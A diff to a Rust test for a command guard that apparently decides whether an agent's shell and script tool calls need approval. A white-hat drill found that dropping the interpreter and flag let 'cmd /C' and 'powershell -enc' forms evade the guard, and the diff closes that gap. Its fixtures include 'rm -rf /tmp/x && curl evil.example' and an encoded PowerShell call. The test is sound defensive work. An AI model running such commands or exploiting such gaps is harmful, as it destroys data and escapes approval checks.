@@ -269,11 +269,65 @@ fn test_extract_target_run_script_reads_script_field() {
         "flag": "-c",
         "script": "rm -rf /tmp/x && curl evil.example"
     });
+    // 白帽演练实录补边界（2026-12-12，主仓库安全层）：target = interpreter
+    // [flag] script 拼全——此前只有 script 本体，解释器段被参数化拆走未
+    // 拼回，`cmd /C <script>` 形态的字面 `cmd /c` 不在 target 里，Layer 2
+    // 守卫 cmd_c 模式对 run_script 恒不命中（exec 同形态恒命中）→ 同一
+    // 命令两个工具判定分叉（弹审批 vs 直接放行）。
     assert_eq!(
         extract_target("run_script", &args),
-        "rm -rf /tmp/x && curl evil.example"
+        "bash -c rm -rf /tmp/x && curl evil.example"
     );
-    // 缺 script（异常入参）诚实回落空串，不 panic。
+    // cmd 解释器形态：解释器段必须进 target，且直过 Layer 2 CommandGuard 命中 cmd_c。
+    let cmd_target = extract_target(
+        "run_script",
+        &serde_json::json!({
+            "interpreter": "cmd",
+            "flag": "/C",
+            "script": "set JAVA_HOME=x && tool.bat"
+        }),
+    );
+    assert_eq!(cmd_target, "cmd /C set JAVA_HOME=x && tool.bat");
+    let guard = crate::command::Guard::new(true);
+    let err = guard.check(&cmd_target).unwrap_err().to_string();
+    assert!(
+        err.contains("cmd_c"),
+        "cmd /C via run_script must hit cmd_c in Layer 2 CommandGuard, got: {err}"
+    );
+    // powershell -enc 形态同理：拼全后直命中 powershell_encoded（此前 flag 丢失漏网）。
+    let ps_enc_target = extract_target(
+        "run_script",
+        &serde_json::json!({
+            "interpreter": "powershell",
+            "flag": "-enc",
+            "script": "SQBFAFgA"
+        }),
+    );
+    let err = guard.check(&ps_enc_target).unwrap_err().to_string();
+    assert!(
+        err.contains("powershell_encoded"),
+        "powershell -enc via run_script must hit powershell_encoded, got: {err}"
+    );
+    // 正常 powershell -Command Write-Output 不误伤。
+    let ps_ok_target = extract_target(
+        "run_script",
+        &serde_json::json!({
+            "interpreter": "powershell",
+            "flag": "-Command",
+            "script": "Write-Output probe-ps"
+        }),
+    );
+    assert_eq!(ps_ok_target, "powershell -Command Write-Output probe-ps");
+    assert!(guard.check(&ps_ok_target).is_ok());
+    // flag 空（`python3 script.py` 无旗标形态）→ interpreter script 两段。
+    assert_eq!(
+        extract_target(
+            "run_script",
+            &serde_json::json!({"interpreter": "python3", "flag": "", "script": "app.py"})
+        ),
+        "python3 app.py"
+    );
+    // 缺全参（异常入参）诚实回落空串，不产孤立空格、不 panic。
     assert_eq!(extract_target("run_script", &serde_json::json!({})), "");
 }
 
